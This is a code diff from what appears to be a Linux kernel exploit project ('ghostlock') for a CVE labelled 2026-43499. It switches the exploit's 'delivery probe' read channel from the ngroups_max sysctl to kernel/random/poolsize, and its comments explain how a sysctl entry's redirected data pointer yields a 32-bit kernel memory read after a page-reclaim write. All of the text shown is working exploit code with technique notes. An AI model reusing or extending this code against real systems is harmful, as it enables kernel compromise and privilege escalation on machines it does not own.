@@ -530,11 +530,14 @@ namespace ghostlock::session::backend {
             return true;
         }
 
-        /* The delivery probe's read channel: `/proc/sys/kernel/ngroups_max`
-         * is a read-only (0444) proc_dointvec entry, so the read is one
-         * inline 32-bit load from whatever its `data` points at. */
-        bool read_ngroups_max(int32_t *value_out) {
-            const int fd = open("/proc/sys/kernel/ngroups_max", O_RDONLY | O_CLOEXEC);
+        /* The delivery probe's read channel: `/proc/sys/kernel/random/poolsize`
+         * is a read-only (0444) proc_dointvec entry in the pure-file leaf
+         * table `random_table`, which is registered in place (the base
+         * `kern_table` file entries are copied at boot and unreadable to a
+         * write), so the read is one inline 32-bit load from whatever its
+         * `data` points at. */
+        bool read_delivery_sysctl(int32_t *value_out) {
+            const int fd = open("/proc/sys/kernel/random/poolsize", O_RDONLY | O_CLOEXEC);
             if (fd < 0) return false;
             char buf[64];
             const ssize_t n = read(fd, buf, sizeof(buf) - 1);
@@ -1131,7 +1134,7 @@ namespace ghostlock::session::backend {
                  * §3.3): prove the reclaimed page before anything links it.
                  * The write is W1's page-free value shape carrying the
                  * candidate page; the read is one inline 32-bit load from it
-                 * through the read-only ngroups_max entry. Every failure is a
+                 * through the read-only poolsize entry. Every failure is a
                  * safe false negative, and a miss never reaches the insert. */
                 const bool lab_skip_probe = [] {
                     const char *v = getenv("GHOSTLOCK_LAB_SKIP_DELIVERY_PROBE");
@@ -1162,19 +1165,20 @@ namespace ghostlock::session::backend {
                                             delivery_target,
                                             prepared + support::kDeliveryProbeOff);
                             /* In-process, the same shape W1 uses: its ladder runs many in-process
-                             * routes per boot with fresh anchor slots. A parked child defers the
-                             * walk's store (measured 2026-12-12: not visible for 200 ms, while
-                             * an in-process W1 lands before its verify). */
+                             * routes per boot with fresh anchor slots. (The earlier "a parked child
+                             * defers the store" reading was the kern_table channel bug: the write
+                             * landed on a boot-time copy the file never reads. With the in-place
+                             * poolsize entry the store is visible to the first poll.) */
                             int32_t before = 0;
-                            const bool have_before = read_ngroups_max(&before);
+                            const bool have_before = read_delivery_sysctl(&before);
                             (void) Cve2026_43499Policy::template attack_write<M>(
                                     session, probe_request, "delivery probe");
-                            /* The walk's store can land after the route
-                             * status reports (measured 2026-12-12 on the
-                             * diting: the entry had not changed 2 s after the
-                             * route, yet held the value later). Wait, bounded,
-                             * for the entry to change away from its pre-write
-                             * value. */
+                            /* The live (in-place) entry is synchronous: the
+                             * store was visible to the first poll on the
+                             * diting (waited 2 ms, 2026-12-12). The bound is a
+                             * safety net for a delayed store; the earlier
+                             * "2 s, changed later" reading was the kern_table
+                             * copy bug, not latency. */
                             int32_t seen = before;
                             int32_t waited_ms = 0;
                             constexpr long kProbePollNs = 2L * 1000L * 1000L;
@@ -1184,7 +1188,7 @@ namespace ghostlock::session::backend {
                                 (void) nanosleep(&tick, nullptr);
                                 waited_ms += kProbePollMs;
                                 int32_t now = 0;
-                                if (!read_ngroups_max(&now)) break;
+                                if (!read_delivery_sysctl(&now)) break;
                                 seen = now;
                                 if (!have_before || now != before) break;
                             }
